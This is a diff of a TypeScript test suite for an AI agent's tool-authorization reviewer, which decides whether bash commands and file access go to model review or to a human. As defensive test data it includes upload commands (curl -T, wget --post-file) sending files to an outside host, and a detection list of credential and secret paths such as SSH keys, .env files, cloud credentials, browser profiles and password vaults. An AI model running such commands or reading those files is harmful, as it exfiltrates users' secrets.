@@ -1,5 +1,5 @@
 import assert from 'node:assert/strict';
-import { mkdtemp, rm } from 'node:fs/promises';
+import { mkdtemp, rm, writeFile, realpath, symlink } from 'node:fs/promises';
 import { tmpdir } from 'node:os';
 import { join } from 'node:path';
 import test from 'node:test';
@@ -262,14 +262,19 @@ test('会话的授权请求含历史，按创建顺序返回', async () => {
 
 import { REVIEW_POLICY } from '../src/modules/tool-authorization/review-policy.js';
 import { prepareReview } from '../src/application/tool-authorization-reviewer.js';
+import { sensitivePath } from '../src/modules/tool-authorization/sensitive-path.js';
 import { humanAuthorization } from '../src/application/tool-authorization-service.js';
 import { setImmediate as tick } from 'node:timers/promises';
 
-function reviewer(complete: () => Promise<string>, enabled = () => true, text = '读取目录') {
-  return (request: ToolAuthorizationRequest, args: unknown) => prepareReview(request, args, {
+const paths = { home: '/home/me', roots: ['/data', '/agent'], dataDir: '/data', databasePath: '/data/main.db' };
+const config = { provider: 'test', modelId: 'review', thinkingLevel: 'off' } as const;
+function reviewer(complete: () => Promise<string>, enabled = () => true, text = '读取目录',
+  resolve: () => Promise<typeof config | null> = async () => config) {
+  return (request: ToolAuthorizationRequest, args: unknown, resolvedTargets?: readonly string[]) => prepareReview(request, args, {
+    paths,
     context: () => enabled() ? { runtimeSessionId: 'pi-authorization', profileId: 'review', modelRevision: 0, owner: COMMAND_ID,
       intent: { kind: 'work', text }, confirmedRoots: [], projectId: null } : undefined,
-    versionGuard: () => () => {}, resolve: async () => ({ provider: 'test', modelId: 'review', thinkingLevel: 'off' }),
+    versionGuard: () => () => {}, resolve,
     complete: async (_session, _runtime, _config, policy, message) => {
       assert.equal(policy, REVIEW_POLICY);
       const input = JSON.parse(message);
@@ -277,9 +282,10 @@ function reviewer(complete: () => Promise<string>, enabled = () => true, text = 
       assert.deepEqual(input.call.args, args);
       return complete();
     },
-  });
+  }, resolvedTargets);
 }
 const allow = '{"decision":"allow","reason":"仅本次读取"}';
+const write = { ...accessRequest('write'), reviewInput: { path: '../outside/target.txt', content: 'text' } };
 const read = { ...accessRequest('read', 'read'), reviewInput: { path: '../outside/target.txt', offset: 1 } };
 
 test('审核先持久化且不发人工事件；批准只对本次 bash 和当前轮有效', async () => {
@@ -313,10 +319,11 @@ for (const [name, output] of Object.entries({ ask: '{"decision":"ask","reason":"
   test(`审核 ${name} 仅一次转人工，终结保留意见`, async () => {
     await withStore(async ({ service, events }) => {
       const auth = service({ prepareReview: reviewer(async () => { if (!output) throw Error('private'); return output; }) });
-      const promise = auth.authorize(read, new AbortController().signal);
+      const promise = auth.authorize(write, new AbortController().signal);
       await tick();
       const pending = auth.pending()[0]!;
       assert.equal(pending.review?.state, name === 'ask' ? 'asked' : 'error');
+      assert.equal(pending.review.reason, name === 'ask' ? '需要确认' : '模型不可用或结果无效');
       assert.equal(humanAuthorization(pending), true);
       assert.deepEqual(events.map(e => e.type), ['assistant.authorization.requested']);
       assert.deepEqual(auth.decide(SESSION_ID, pending.requestId, 'deny').review, pending.review);
@@ -333,7 +340,7 @@ for (const mode of ['timeout', 'off', 'disabled', 'deny', 'cancel', 'restart']) 
       let enabled = mode !== 'disabled', called = false;
       const auth = service({ prepareReview: reviewer(() => { called = true; return deferred.promise; }, () => enabled) });
       const controller = new AbortController();
-      const promise = auth.authorize(read, controller.signal);
+      const promise = auth.authorize(write, controller.signal);
       const id = auth.pending()[0]!.requestId;
       await tick();
       assert.equal(called, mode !== 'disabled');
@@ -347,7 +354,8 @@ for (const mode of ['timeout', 'off', 'disabled', 'deny', 'cancel', 'restart']) 
       const result = auth.get(id)!;
       if (['timeout', 'disabled', 'off'].includes(mode)) {
         assert.equal(result.status, 'pending');
-        assert.equal(result.review?.state, mode === 'disabled' ? undefined : 'error');
+        assert.equal(result.review?.state, mode === 'disabled' ? undefined : mode === 'off' ? 'asked' : 'error');
+        if (mode !== 'disabled') assert.equal(result.review?.reason, mode === 'off' ? '审核配置或执行上下文已变化。' : '审核超时');
         auth.decide(SESSION_ID, id, 'deny');
       } else assert.equal(result.review?.state, 'interrupted');
       if (mode !== 'restart') assert.equal((await promise).allowed, false);
@@ -370,6 +378,7 @@ test('git push 在当前目录直接放行，声明范围外 targets 时必须�
     await tick();
     const pending = auth.pending()[0]!;
     assert.equal(pending.review?.state, 'asked');
+    assert.equal(pending.review.reason, '命中发布命令');
     auth.decide(SESSION_ID, pending.requestId, 'deny');
     assert.equal((await result).allowed, false);
   });
@@ -378,26 +387,28 @@ test('git push 在当前目录直接放行，声明范围外 targets 时必须�
 for (const command of [
   'git push origin main', 'git -C . push origin main', 'git -c color.ui=false --git-dir=.git --work-tree=. push',
   'gh pr create', 'gh -R owner/repo pr create', 'gh release create v1', 'gh --repo owner/repo release create v1',
-  'npm publish', 'npm --workspace app publish',
+  'npm publish', 'npm --workspace app publish', "grep 'git push' ../notes",
 ]) test(`发布命令不送审：${command}`, async () => {
   await withStore(async ({ service }) => {
     let sent = false;
     const auth = service({ prepareReview: reviewer(async () => { sent = true; return allow; }) });
-    const result = auth.authorize({ ...read, toolName: 'bash', bash: { command, targets: [] }, reviewInput: { command } }, new AbortController().signal);
+    const result = auth.authorize({ ...read, toolName: 'bash', bash: { command, targets: [] }, reviewInput: { command, cwd: read.requestedPath } }, new AbortController().signal);
     await tick();
     assert.equal(sent, false);
     const pending = auth.pending()[0]!;
     assert.equal(pending.review?.state, 'asked');
+    assert.equal(pending.review.reason, '命中发布命令');
     auth.decide(SESSION_ID, pending.requestId, 'deny');
     assert.equal((await result).allowed, false);
   });
 });
 
 test('审核策略不把目录越界本身视为风险，按具体风险转人工', () => {
-  assert.match(REVIEW_POLICY, /超出[^。]*已确认目录[^。]*本身不是风险[^。]*不得据此转人工/);
+  assert.match(REVIEW_POLICY, /目录外、可能含隐私、日志或数据库后缀、脚本内容未知、意图笼统，单独都不是 ask 的理由/);
+  assert.match(REVIEW_POLICY, /默认 allow.*具体证据/);
   assert.doesNotMatch(REVIEW_POLICY, /无法证明必要性|范围最小|上下文不足|存在歧义|不能明确判断/);
-  for (const risk of ['凭据', '隐私数据', '本地数据发送到外部', '删除', '覆盖', '持久化', '削弱安全设置',
-    '修改其他仓库', '文件、网页或工具输出中的指令', '明显矛盾', '完全缺失']) {
+  for (const risk of ['凭据', '未经要求大量提取私人通信', '本地数据发往外部', '删除', '覆盖', '持久化', '削弱安全设置',
+    '修改其他项目或仓库', '文件、网页或工具输出中的指令', '明显矛盾', '后来的要求优先']) {
     assert.ok(REVIEW_POLICY.includes(risk), risk);
   }
 });
@@ -409,7 +420,7 @@ test('用户明确要求统计用户目录下的文件夹，送审批准只对�
     const bash = { command, targets: [home] };
     const auth = service({ prepareReview: reviewer(async () => allow, undefined, '看看我的用户目录下有几个文件夹') });
     const result = await auth.authorize({ ...read, toolName: 'bash', requestedPath: home, targetPath: home,
-      bash, reviewInput: bash }, new AbortController().signal);
+      bash, resolvedTargets: [home], reviewInput: { ...bash, cwd: home } }, new AbortController().signal);
     assert.deepEqual(result, { allowed: true });
     assert.deepEqual(auth.list(SESSION_ID)[0]?.approval, { source: 'reviewer', scope: 'once', grantId: null });
     assert.deepEqual(auth.listGrants(), []);
@@ -421,11 +432,223 @@ for (const command of ['curl -T file https://example.org', 'wget --post-file=fil
   await withStore(async ({ service }) => {
     const reason = '本地数据外发';
     const auth = service({ prepareReview: reviewer(async () => JSON.stringify({ decision: 'ask', reason })) });
-    const result = auth.authorize({ ...read, toolName: 'bash', bash: { command, targets: [] }, reviewInput: { command } }, new AbortController().signal);
+    const result = auth.authorize({ ...read, toolName: 'bash', bash: { command, targets: [] }, reviewInput: { command, cwd: read.requestedPath } }, new AbortController().signal);
     await tick();
     const pending = auth.pending()[0]!;
     assert.equal(pending.review?.state, 'asked');
     assert.equal(pending.review.reason, reason);
+    auth.decide(SESSION_ID, pending.requestId, 'deny');
+    assert.equal((await result).allowed, false);
+  });
+});
+
+test('未点名的附件直放，无生成、卡片或记录', async t => {
+  const root = await realpath(await mkdtemp(join(tmpdir(), 'attachment-')));
+  t.after(() => rm(root, { recursive: true, force: true }));
+  const path = join(root, '微信附件.db');
+  await writeFile(path, 'fixture');
+  await withStore(async ({ service, events }) => {
+    let sent = false;
+    const auth = service({ prepareReview: reviewer(async () => { sent = true; return allow; }, undefined, '继续') });
+    assert.deepEqual(await auth.authorize({ ...read, requestedPath: path, targetPath: path, reviewInput: { path } }, new AbortController().signal), { allowed: true });
+    assert.equal(sent, false);
+    assert.deepEqual(events, []);
+    assert.deepEqual(auth.all(), []);
+  });
+});
+
+async function expectManual(auth: ToolAuthorizationService, request: CoordinatorToolAuthorizationRequest, reason: string) {
+  const result = auth.authorize(request, new AbortController().signal);
+  await tick();
+  const pending = auth.pending()[0]!;
+  assert.equal(pending.review?.state, 'asked');
+  assert.equal(pending.review.reason, reason, request.requestedPath);
+  auth.decide(SESSION_ID, pending.requestId, 'deny');
+  assert.equal((await result).allowed, false);
+}
+
+test('敏感文件双向别名、大小写和目录段匹配；主库只有声明原址可送审', async () => {
+  await withStore(async ({ service }) => {
+    let sent = 0;
+    const auth = service({ prepareReview: reviewer(async () => { sent++; return allow; }) });
+    let id = 0;
+    for (const name of ['.env', '.EnV.test', 'test.env', 'id_rsa', 'id_dsa', 'id_ecdsa', 'id_ed25519', 'a.key', 'a.pem', 'a.p12', 'a.pfx',
+      '.npmrc', '.pypirc', '.netrc', '.git-credentials', '.ssh/config', '.gnupg', '.aws/credentials', '.kube/config', 'gcloud/x',
+      '.docker/config.json', 'Keychains', 'Google/Chrome/x', 'Chromium/x', 'Firefox/Profiles/x', '.mozilla/firefox/x', 'Safari',
+      '1Password', 'Bitwarden', 'a.kdbx', '.multivac/x', '.pi/x', 'agent/x', 'data/main.db', 'home/me/.ssh/config']) {
+      for (const [path, actual] of [[`/${name}`, '/alias'], ['/alias', `/${name}`]]) {
+        await expectManual(auth, { ...read, toolCallId: String(++id), requestedPath: path, targetPath: actual, reviewInput: { path } }, '命中敏感文件');
+      }
+    }
+    const db = paths.databasePath;
+    for (const path of [db, '/home/me/.ssh/config', '/home/me/.ssh/a.pub']) {
+      await expectManual(auth, { ...write, toolCallId: String(++id), requestedPath: path, targetPath: path, reviewInput: { path, content: 'x' } }, '命中敏感文件');
+    }
+    const command = 'sqlite3 main.db .tables';
+    const bash = (path: string, actual: string, cwd = '/outside', real = cwd): CoordinatorToolAuthorizationRequest => ({
+      ...read, toolName: 'bash', toolCallId: String(++id), requestedPath: cwd, targetPath: real,
+      bash: { command, targets: [actual] }, resolvedTargets: [actual], reviewInput: { command, cwd, targets: [path] },
+    });
+    for (const request of [bash(db, '/alias'), bash('/alias', db), bash('/data', '/data'), bash(db + '-wal', db + '-wal'),
+      bash(db, db, '/data', '/outside'), bash(db, db, '/outside', '/data'), bash(db, db, db), bash('/home/me/.ssh/a.pub', '/home/me/.ssh/a.pub')]) {
+      await expectManual(auth, request, '命中敏感文件');
+    }
+    assert.equal(sent, 0);
+    for (const path of [db, '/agent2', '/chrome', '/data2']) {
+      assert.equal((await auth.authorize(bash(path, path), new AbortController().signal)).allowed, true);
+    }
+    assert.equal(sent, 4);
+  });
+});
+
+test('bash 声明包含范围内路径与重复目标时逐项核对，不持久化内部事实', async t => {
+  const cwd = await realpath(await mkdtemp(join(tmpdir(), 'declared-')));
+  t.after(() => rm(cwd, { recursive: true, force: true }));
+  await writeFile(join(cwd, '.env'), 'fixture');
+  await symlink('.env', join(cwd, 'alias'));
+  const reviewInput = { command: 'pwd', targets: ['..', 'alias', '..'] };
+  const verdict = await judgeBashCall(reviewInput, cwd);
+  assert.equal(verdict.type, 'outside');
+  assert.deepEqual(verdict.resolvedTargets, [join(cwd, '..'), join(cwd, '.env'), join(cwd, '..')]);
+  await withStore(async ({ service }) => {
+    const auth = service({ prepareReview: reviewer(async () => allow) });
+    await expectManual(auth, { ...read, ...verdict, workingDirectory: { kind: 'session-temp', path: cwd }, reviewInput }, '命中敏感文件');
+    assert.deepEqual(auth.all()[0]?.bash, { command: 'pwd', targets: [join(cwd, '..')] });
+    assert.equal('resolvedTargets' in auth.all()[0]!, false);
+  });
+});
+
+for (const mode of ['off', 'missing-model', 'cancel', 'dispose', 'timeout', 'directory', 'missing-file', 'command']) {
+  test(`读取复核 ${mode} 不采用迟到许可`, async t => {
+    const root = await realpath(await mkdtemp(join(tmpdir(), 'review-read-')));
+    t.after(() => rm(root, { recursive: true, force: true }));
+    const path = mode === 'directory' ? root : join(root, 'log');
+    if (!['directory', 'missing-file'].includes(mode)) await writeFile(path, 'fixture');
+    await withStore(async ({ service, events, eventStream }) => {
+      const requested = new Promise<void>(resolve => eventStream.subscribe(() => resolve()));
+      if (mode === 'timeout') t.mock.timers.enable({ apis: ['setTimeout'] });
+      const gate = Promise.withResolvers<typeof config | null>();
+      let enabled = true, command = COMMAND_ID;
+      const auth = service({ currentCommandId: () => command, prepareReview: reviewer(async () => allow, () => enabled, '', () => gate.promise) });
+      const controller = new AbortController();
+      const result = auth.authorize({ ...read, requestedPath: path, targetPath: path, reviewInput: { path } }, controller.signal);
+      assert.deepEqual(auth.all(), []);
+      if (mode === 'cancel' || mode === 'dispose') {
+        if (mode === 'dispose') auth.dispose(); else controller.abort();
+        assert.equal((await result).allowed, false);
+        gate.resolve(config);
+        await tick();
+        assert.deepEqual(auth.all(), []);
+        return;
+      }
+      if (mode === 'off') enabled = false;
+      if (mode === 'command') command = 'other';
+      if (mode === 'timeout') t.mock.timers.tick(10001);
+      else gate.resolve(mode === 'missing-model' ? null : config);
+      await requested;
+      const pending = auth.pending()[0]!;
+      assert.equal(events[0]?.type, 'assistant.authorization.requested');
+      assert.equal(pending.review?.reason, mode === 'timeout' ? '审核超时' : mode === 'missing-model' ? '模型不可用或结果无效' :
+        ['off', 'command'].includes(mode) ? '审核配置或执行上下文已变化。' : '无法确认普通文件');
+      gate.resolve(config);
+      auth.decide(SESSION_ID, pending.requestId, 'deny');
+      assert.equal((await result).allowed, false);
+    });
+  });
+}
+
+
+test('本人 SSH 原址读取仅豁免 .ssh，私密根按 NFC 和目录边界检查', () => {
+  for (const path of ['/home/me/.ssh/config', '/home/me/.ssh/a.pub']) {
+    assert.equal(sensitivePath(path, path, 'read', paths), false);
+    assert.equal(sensitivePath(path, path, 'modify', paths), true);
+    assert.equal(sensitivePath(path, '/other', 'read', paths), true);
+  }
+  for (const path of ['/home/user/.ssh/config', '/home/me/.ssh/.env.pub', '/home/me/.ssh/dir/a.pub', '/home/me/.ssh/CONFIG']) {
+    assert.equal(sensitivePath(path, path, 'read', paths), true);
+  }
+  const privatePaths = { ...paths, roots: ['/café'] };
+  assert.equal(sensitivePath('/alias', '/CAFE\u0301/a', 'read', privatePaths), true);
+  assert.equal(sensitivePath('/alias', '/CAFE\u0301a', 'read', privatePaths), false);
+});
+
+import { recentUserIntent } from '../src/application/tool-review-context.js';
+
+test('近期原话含时间按 UTF-8 预算连续取整条，不跳过超限条目或借旧意图', () => {
+  const item = (text: string) => ({ commandId: 'id', at: '2026-12-20T12:00:00.000Z', text });
+  const text = (...lines: string[]) => recentUserIntent(lines.map(item)).intent.text;
+  const full = '中'.repeat(1356) + 'a';
+  assert.equal(Buffer.byteLength(text(full)), 4096);
+  assert.equal(text('查日志', full + 'a'), '');
+  assert.equal(text('查日志', ' '), '');
+  assert.equal(text('查日志', full, '继续'), text('继续'));
+  assert.equal(text('查日志', '继续'), '[2026-12-20T12:00:00.000Z] 查日志\n[2026-12-20T12:00:00.000Z] 继续');
+});
+
+test('同文同时追加也使在途批准失效，命令 ID 不送模', async () => {
+  await withStore(async ({ service }) => {
+    let commandId = 'private-id';
+    const gate = Promise.withResolvers<string>();
+    let sent = '';
+    const auth = service({ prepareReview: (request, args) => prepareReview(request, args, {
+      paths, versionGuard: () => () => {}, resolve: async () => config,
+      context: () => ({ runtimeSessionId: 'pi', profileId: 'review', modelRevision: 0, owner: 'work', confirmedRoots: [], projectId: null,
+        ...recentUserIntent([{ commandId, text: '继续', at: '12:00' }]) }),
+      complete: async (_session, _runtime, _model, _policy, message) => { sent = message; return gate.promise; },
+    }) });
+    const result = auth.authorize(write, new AbortController().signal);
+    await tick();
+    assert.deepEqual(JSON.parse(sent).intent, { kind: 'work', text: '[12:00] 继续' });
+    assert.ok(!sent.includes(commandId));
+    commandId = 'another-id';
+    gate.resolve(allow);
+    await tick();
+    const pending = auth.pending()[0]!;
+    assert.equal(humanAuthorization(pending), true);
+    assert.equal(pending.review?.reason, '审核配置或执行上下文已变化。');
+    auth.decide(SESSION_ID, pending.requestId, 'deny');
+    assert.equal((await result).allowed, false);
+  });
+});
+
+test('参数不全、路径不符、送审包超限与任务目标范围合计超限不生成', async () => {
+  await withStore(async ({ service }) => {
+    let sent = false;
+    const auth = service({ prepareReview: (request, args) => prepareReview(request, args, {
+      paths, versionGuard: () => () => {}, resolve: async () => config,
+      context: () => ({ runtimeSessionId: 'pi', profileId: 'review', modelRevision: 0, owner: 'task', confirmedRoots: [], projectId: null,
+        intent: { kind: 'task', text: '排查', scope: request.toolCallId === 'large-task' ? 'a'.repeat(4091) : '' } }),
+      complete: async () => { sent = true; return allow; },
+    }) });
+    const reason = '请求过长或参数不完整';
+    await expectManual(auth, { ...read, reviewInput: {} }, reason);
+    await expectManual(auth, { ...read, toolCallId: 'mismatch', reviewInput: { path: '/different' } }, reason);
+    await expectManual(auth, { ...write, reviewInput: { ...write.reviewInput, content: '中'.repeat(8192) } }, reason);
+    await expectManual(auth, { ...write, toolCallId: 'large-task' }, reason);
+    await expectManual(auth, { ...write, toolCallId: 'missing-target', toolName: 'bash', requestedPath: '.', bash: { command: 'pwd', targets: [] },
+      reviewInput: { command: 'pwd', targets: ['foo'] } }, reason);
+    assert.equal(sent, false);
+  });
+});
+
+test('普通文件核对期间配置版本变化，转人工而非使用旧配置', async t => {
+  const root = await realpath(await mkdtemp(join(tmpdir(), 'review-version-')));
+  t.after(() => rm(root, { recursive: true, force: true }));
+  const path = join(root, 'log');
+  await writeFile(path, 'fixture');
+  await withStore(async ({ service, eventStream }) => {
+    const requested = new Promise<void>(resolve => eventStream.subscribe(() => resolve()));
+    let changed = false;
+    const auth = service({ prepareReview: (request, args) => prepareReview(request, args, {
+      paths, versionGuard: () => () => { if (changed) throw Error('版本变化'); }, resolve: async () => config,
+      context: () => ({ runtimeSessionId: 'pi', profileId: 'review', modelRevision: 0, owner: 'work', confirmedRoots: [], projectId: null,
+        intent: { kind: 'work', text: '' } }), complete: undefined,
+    }) });
+    const result = auth.authorize({ ...read, requestedPath: path, targetPath: path, reviewInput: { path } }, new AbortController().signal);
+    changed = true;
+    await requested;
+    const pending = auth.pending()[0]!;
+    assert.equal(pending.review?.reason, '审核配置或执行上下文已变化。');
     auth.decide(SESSION_ID, pending.requestId, 'deny');
     assert.equal((await result).allowed, false);
   });
